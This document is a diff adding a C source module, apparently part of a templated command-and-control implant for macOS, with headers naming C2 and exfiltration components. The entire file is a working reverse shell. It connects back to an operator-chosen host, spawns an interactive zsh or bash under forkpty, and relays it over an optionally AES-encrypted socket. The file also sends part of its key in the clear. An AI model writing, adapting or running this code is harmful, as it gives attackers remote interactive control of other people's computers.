@@ -1,0 +1,140 @@
+#include "mod_shell.h"
+#include "c2_cmd.h"
+#include "c2_exfil.h"
+
+#include <unistd.h>
+#include <util.h>        /* forkpty() on macOS */
+#include <sys/socket.h>
+#include <sys/wait.h>
+#include <sys/select.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <netdb.h>
+#include <fcntl.h>
+#include <errno.h>
+#include <signal.h>
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <time.h>
+#include <pthread.h>
+
+{% if config.transport_key is defined and config.transport_key %}
+#include "c2_aes.h"
+static const uint8_t _shell_aes_key[] = {{ config.transport_key }};
+{% endif %}
+
+int mod_shell_init(void)    { return 0; }
+void mod_shell_cleanup(void) {}
+int mod_shell_tick(const char *host, int port) { (void)host; (void)port; return 0; }
+
+static int _connect_back(const char *host, int port) {
+    struct addrinfo hints = {0}, *res = NULL;
+    hints.ai_family   = AF_UNSPEC;
+    hints.ai_socktype = SOCK_STREAM;
+    char ps[8]; snprintf(ps, sizeof(ps), "%d", port);
+    if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) return -1;
+    int s = socket(res->ai_family, SOCK_STREAM, 0);
+    if (s >= 0 && connect(s, res->ai_addr, res->ai_addrlen) != 0) {
+        close(s); s = -1;
+    }
+    freeaddrinfo(res);
+    return s;
+}
+
+typedef struct {
+    int sock;
+    int master_fd;
+    pid_t child_pid;
+{% if config.transport_key is defined and config.transport_key %}
+    aes256_ctr_t ctr_recv;
+    aes256_ctr_t ctr_send;
+{% endif %}
+} _shell_relay_t;
+
+static void *_shell_relay_thread(void *arg) {
+    _shell_relay_t *r = (_shell_relay_t *)arg;
+    unsigned char buf[4096];
+    for (;;) {
+        fd_set fds;
+        FD_ZERO(&fds);
+        FD_SET(r->sock, &fds);
+        FD_SET(r->master_fd, &fds);
+        int nfds = (r->sock > r->master_fd ? r->sock : r->master_fd) + 1;
+        struct timeval tv = { 1, 0 };
+        int rc = select(nfds, &fds, NULL, NULL, &tv);
+        if (rc < 0 && errno != EINTR) break;
+
+        if (FD_ISSET(r->sock, &fds)) {
+            int n = (int)read(r->sock, buf, sizeof(buf));
+            if (n <= 0) break;
+{% if config.transport_key is defined and config.transport_key %}
+            aes256_ctr_crypt(&r->ctr_recv, buf, n);
+{% endif %}
+            if (write(r->master_fd, buf, n) != n) break;
+        }
+        if (FD_ISSET(r->master_fd, &fds)) {
+            int n = (int)read(r->master_fd, buf, sizeof(buf));
+            if (n <= 0) break;
+{% if config.transport_key is defined and config.transport_key %}
+            aes256_ctr_crypt(&r->ctr_send, buf, n);
+{% endif %}
+            if (write(r->sock, buf, n) != n) break;
+        }
+
+        int wstatus = 0;
+        if (waitpid(r->child_pid, &wstatus, WNOHANG) == r->child_pid) break;
+    }
+
+    close(r->sock);
+    close(r->master_fd);
+    waitpid(r->child_pid, NULL, 0);
+    free(r);
+    return NULL;
+}
+
+int mod_shell_trigger(const char *host, int port) {
+    int sock = _connect_back(host, port);
+    if (sock < 0) return -1;
+
+    _shell_relay_t *relay = (_shell_relay_t *)calloc(1, sizeof(_shell_relay_t));
+    if (!relay) { close(sock); return -1; }
+    relay->sock = sock;
+
+{% if config.transport_key is defined and config.transport_key %}
+    uint8_t _nonces[32] = {0};
+    { int _rfd = open("/dev/urandom", O_RDONLY); if (_rfd >= 0) { read(_rfd, _nonces, 32); close(_rfd); } }
+    send(sock, (const char *)_shell_aes_key, 4, 0);
+    send(sock, (const char *)_nonces, 32, 0);
+    aes256_ctr_init(&relay->ctr_recv, _shell_aes_key, _nonces + 16);
+    aes256_ctr_init(&relay->ctr_send, _shell_aes_key, _nonces);
+{% endif %}
+
+    pid_t pid = forkpty(&relay->master_fd, NULL, NULL, NULL);
+    if (pid < 0) { close(sock); free(relay); return -1; }
+
+    if (pid == 0) {
+        /* child — become shell; forkpty already closed master fd; close all other inherited fds */
+        for (int fd = 3; fd < 1024; fd++) close(fd);
+        char *const argv[] = { "/bin/zsh", "-i", NULL };
+        execv("/bin/zsh", argv);
+        execv("/bin/bash", (char *const[]){ "/bin/bash", "-i", NULL });
+        _exit(1);
+    }
+
+    relay->child_pid = pid;
+
+    /* Run relay in background thread so dispatch thread stays free */
+    pthread_t t;
+    pthread_attr_t attr;
+    pthread_attr_init(&attr);
+    pthread_attr_setdetachstate(&attr, PTHREAD_CREATE_DETACHED);
+    if (pthread_create(&t, &attr, _shell_relay_thread, relay) != 0) {
+        close(sock); close(relay->master_fd);
+        waitpid(pid, NULL, 0); free(relay);
+        pthread_attr_destroy(&attr);
+        return -1;
+    }
+    pthread_attr_destroy(&attr);
+    return 0;
+}
